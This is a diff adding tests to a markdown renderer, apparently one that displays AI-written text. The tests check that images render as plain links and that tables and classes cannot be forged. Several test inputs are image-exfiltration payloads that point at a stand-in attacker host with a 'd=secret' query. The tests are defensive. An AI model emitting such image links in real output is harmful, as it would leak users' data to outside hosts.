@@ -28,12 +28,39 @@ describe("renderMarkdown", () => {
     expect(html).toContain("&lt;script&gt;");
   });
 
+  it("never loads an image: markdown images read as links, with no img tag or src", () => {
+    for (const src of [
+      "![chart](https://evil.example/p.png?d=secret)",
+      "![](https://evil.example/p.gif)",
+      "![x][r]\n\n[r]: https://evil.example/p.png?d=secret",
+      "![x](data:image/svg+xml;base64,PHN2Zz48L3N2Zz4=)",
+      '<img src="https://evil.example/p.png">',
+    ]) {
+      const html = renderMarkdown(src);
+      // No real tag that loads anything (escaped text such as `&lt;img` is only text).
+      expect(html, src).not.toMatch(/<(img|picture|source|video|audio|link|object|embed)\b|\ssrcset=|<[^>]*\ssrc=/i);
+    }
+    const linked = renderMarkdown("![chart](https://evil.example/p.png)");
+    expect(linked).toContain('<a href="https://evil.example/p.png">chart (image)</a>');
+    // A data: image has no allowed address, so it is text only.
+    expect(renderMarkdown("![x](data:image/png;base64,AAAA)")).not.toContain("href=");
+  });
+
   it("keeps only highlighting classes", () => {
     const html = renderMarkdown('```rust\nfn x() {}\n```');
     expect(html).toContain('class="hljs language-rust"');
     // Model-written HTML is escaped, so it cannot carry app classes either.
     const sneaky = renderMarkdown('<span class="dn-btn hljs-keyword">x</span>');
     expect(sneaky).not.toMatch(/<span class=/);
+  });
+
+  it("puts each table in a box of its own, and text that looks like a table tag stays text", () => {
+    const html = renderMarkdown("| a | b |\n| - | - |\n| 1 | 2 |\n\n`<table>` and </table> in prose");
+    expect(html.match(/<div class="md-table"><table>/g)).toHaveLength(1);
+    expect(html.match(/<\/table><\/div>/g)).toHaveLength(1);
+    expect(html).toContain("&lt;table&gt;");
+    // The model cannot make the box or any other class of ours.
+    expect(renderMarkdown('<div class="md-table">x</div>')).not.toContain('<div class="md-table">x');
   });
 
   it("keeps https links", () => {
